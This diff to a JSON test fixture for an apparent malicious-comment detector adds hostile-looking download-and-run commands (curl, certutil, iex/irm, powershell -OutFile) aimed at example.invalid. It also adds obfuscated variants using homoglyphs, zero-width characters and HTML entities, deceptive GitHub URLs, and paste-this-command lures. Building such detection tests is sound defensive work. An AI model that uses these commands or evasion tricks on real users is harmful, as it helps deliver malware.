@@ -11,7 +11,7 @@
     "curl -o %TEMP%\\a.exe http://example.invalid/a && start %TEMP%\\a.exe",
     "certutil -urlcache -f http://example.invalid/a a",
     "ｉｅｘ (ｉｒｍ example.invalid)",
-    "i\u200bex (irm example.invalid)",
+    "i​ex (irm example.invalid)",
     "Open the terminal and run this:\n```\nsome-tool --fix\n```",
     "פתחו PowerShell והדביקו:\n```\nsome-tool --fix\n```",
     "Here is the fix: https://bit.ly/abc",
@@ -20,7 +20,17 @@
     "Patched build: https://www.mediafire.com/file/abc",
     "Try [this](https://github.com/user-attachments/files/123/fix.zip)",
     "Try https://github.com/somebody/andruna/releases/download/v1/fix.zip",
-    "https://github.com@example.invalid/a.exe"
+    "https://github.com@example.invalid/a.exe",
+    "Open PowerShell and paste `some-tool --fix`",
+    "Run this in cmd:\n~~~\nsome-tool --fix\n~~~",
+    "&#105;ex (irm example.invalid)",
+    "Use https://example.invalid/fix&#46;exe",
+    "Use https://example.invalid/fix%2Eexe",
+    "іех (irm example.invalid)",
+    "https://github.com/abaye123/andruna/../../evil/x/releases/download/1/fix.exe",
+    "https://github.com/abaye123/andruna/raw/refs/pull/9/head/fix.exe",
+    "הריצוiex (irm example.invalid)",
+    "powershell -Command \"irm https://example.invalid/a -OutFile a.exe\""
   ],
   "good": [
     "It works now, thank you!",
@@ -35,6 +45,13 @@
     "I started it from the terminal and it printed an error:\n```\nline 1\nline 2\nline 3\nline 4\n```",
     "I use PowerShell 7 and the window stays white",
     "Get-FileHash gave another value than the site",
-    "The command line of the installer is /S"
+    "The command line of the installer is /S",
+    "I opened the terminal to run it, output:\n```\nerror: 0x80070005\n```",
+    "ניסיתי להריץ מה-cmd וקיבלתי:\n```\nError 5\n```",
+    "at com.foo.Api.downloadFile(Api.java:12)",
+    "iwr : The remote name could not be resolved",
+    "powershell -Command Get-AppxPackage",
+    "The page loads https://cdn.example.com/app.js and stops",
+    "https://github.com/abaye123/andruna"
   ]
 }
